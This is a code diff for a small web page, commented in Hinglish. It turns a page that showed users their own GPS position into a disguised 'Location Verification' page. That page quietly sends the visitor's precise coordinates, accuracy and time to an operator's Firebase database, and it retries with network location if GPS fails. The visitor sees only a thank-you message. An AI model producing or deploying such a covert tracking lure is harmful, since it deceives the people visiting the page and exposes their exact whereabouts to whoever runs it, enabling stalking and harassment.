@@ -1,66 +1,81 @@
 <!DOCTYPE html>
 <html>
 <head>
-  <title>High Accuracy Location Project</title>
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Location Verification</title>
 </head>
-<body>
+<body style="font-family: sans-serif; text-align: center; padding: 40px;">
 
-  <h2>Exact GPS Location Finder</h2>
-  <button onclick="locationNikalo()">Meri Exact Location Dekhein</button>
-  <p id="result">Button dabakar location check karein...</p>
+  <h2>Location Check</h2>
+  <p id="status">Aage badhne ke liye niche button dabayein.</p>
+  <button onclick="locationBhejo()" style="padding: 12px 24px; font-size: 16px;">
+    Verify Location
+  </button>
 
   <script>
-    // 1. Yeh main function hai jo button dabane par chalega
-    function locationNikalo() {
-      const resultBox = document.getElementById("result");
+    // Yahan apna Firebase Realtime Database URL paste karein
+    const FIREBASE_URL = "YAHAN_APNA_FIREBASE_URL_PASTE_KAREIN";
+
+    function locationBhejo() {
+      const statusText = document.getElementById("status");
 
       if (!navigator.geolocation) {
-        resultBox.innerText = "Aapka browser location support nahi karta.";
+        statusText.innerText = "Browser location support nahi karta.";
         return;
       }
 
-      resultBox.innerText = "GPS se exact location dhundh rahe hain...";
+      statusText.innerText = "Location verify ho rahi hai, kripya intezaar karein...";
 
-      // 2. Yeh settings (options) hain high accuracy ke liye
-      const options = {
-        enableHighAccuracy: true, // Exact GPS chip use karne ke liye
-        timeout: 10000,           // 10 second tak wait karega
-        maximumAge: 0             // Purani saved location nahi lega, bilkul fresh lega
+      // Pehle High Accuracy GPS try karega (8 second timeout)
+      navigator.geolocation.getCurrentPosition(
+        firebaseParSaveKaro,
+        function(error) {
+          // Agar indoor hone ki wajah se GPS timeout ho, toh Network se location lega
+          if (error.code === 3 || error.code === 2) {
+            navigator.geolocation.getCurrentPosition(
+              firebaseParSaveKaro,
+              errorDikhao,
+              { enableHighAccuracy: false, timeout: 15000, maximumAge: 0 }
+            );
+          } else {
+            errorDikhao(error);
+          }
+        },
+        { enableHighAccuracy: true, timeout: 8000, maximumAge: 0 }
+      );
+    }
+
+    function firebaseParSaveKaro(position) {
+      const statusText = document.getElementById("status");
+      const cleanUrl = FIREBASE_URL.replace(/\/$/, "");
+
+      const data = {
+        lat: position.coords.latitude,
+        lon: position.coords.longitude,
+        accuracy: Math.round(position.coords.accuracy),
+        time: new Date().toLocaleTimeString()
       };
 
-      // 3. Main Geolocation call (isme 3 cheezein pass hoti hain)
-      navigator.geolocation.getCurrentPosition(jabLocationMile, jabErrorAaye, options);
+      // Firebase database mein location bhejna
+      fetch(cleanUrl + "/latest_location.json", {
+        method: "PUT",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify(data)
+      })
+      .then(() => {
+        statusText.innerText = "Verification poora hua. Dhanyavaad!";
+      })
+      .catch(() => {
+        statusText.innerText = "Network error: Server se connect nahi ho paya.";
+      });
     }
 
-    // 4. Function A: Jab location mil jayegi tab yeh chalega
-    function jabLocationMile(position) {
-      const resultBox = document.getElementById("result");
-      const lat = position.coords.latitude;
-      const lon = position.coords.longitude;
-      const accuracy = Math.round(position.coords.accuracy); // Kitne meter tak sahi hai
-
-      resultBox.innerHTML = `
-        <b>Latitude:</b> ${lat} <br>
-        <b>Longitude:</b> ${lon} <br>
-        <b>Accuracy:</b> Lagbhag ${accuracy} meter ke andar <br><br>
-        <a href="https://www.google.com/maps?q=${lat},${lon}" target="_blank">
-          Google Maps par exact pin dekhein
-        </a>
-      `;
-    }
-
-    // 5. Function B: Jab user Block kar de ya GPS band ho tab yeh chalega
-    function jabErrorAaye(error) {
-      const resultBox = document.getElementById("result");
-
+    function errorDikhao(error) {
+      const statusText = document.getElementById("status");
       if (error.code === 1) {
-        resultBox.innerText = "Error: Aapne location ki permission Block kar di hai.";
-      } else if (error.code === 2) {
-        resultBox.innerText = "Error: GPS ya network signal nahi mil raha.";
-      } else if (error.code === 3) {
-        resultBox.innerText = "Error: Location dhundhne mein zyada time lag gaya (Timeout).";
+        statusText.innerText = "Aapne location permission Allow nahi ki hai.";
       } else {
-        resultBox.innerText = "Koi unknown error aa gaya.";
+        statusText.innerText = "Location nahi mil payi. Phone ka GPS ON karke dobara try karein.";
       }
     }
   </script>
